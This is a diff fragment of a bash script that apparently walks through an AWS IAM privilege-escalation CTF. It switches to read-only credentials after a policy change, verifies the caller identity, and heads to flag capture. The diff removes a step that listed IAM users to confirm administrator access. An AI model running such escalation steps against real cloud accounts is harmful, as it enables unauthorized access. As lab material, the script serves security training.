@@ -183,18 +183,10 @@ echo -e "${GREEN}✓ Sleeping for 15 seconds to let the policy propagate${NC}\n"
 sleep 15
 
 # [OBSERVATION] Step 7: Verify admin access
-echo -e "${YELLOW}Step 7: Verifying administrator access${NC}"
 use_readonly_creds
 show_cmd "ReadOnly" "aws sts get-caller-identity --query 'Arn' --output text"
 CURRENT_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "Current identity: $CURRENT_IDENTITY"
-
-# Test admin permissions
-echo "Testing admin permissions (listing IAM users)..."
-show_cmd "ReadOnly" "aws iam list-users --query 'Users[*].UserName' --output text"
-IAM_USERS=$(aws iam list-users --query 'Users[*].UserName' --output text | head -5)
-echo "Successfully listed IAM users: $IAM_USERS"
-echo -e "${GREEN}✓ Confirmed administrator access!${NC}\n"
 
 # [EXPLOIT] Step 8: Capture the CTF flag
 echo -e "${YELLOW}Step 8: Capturing the CTF flag${NC}"
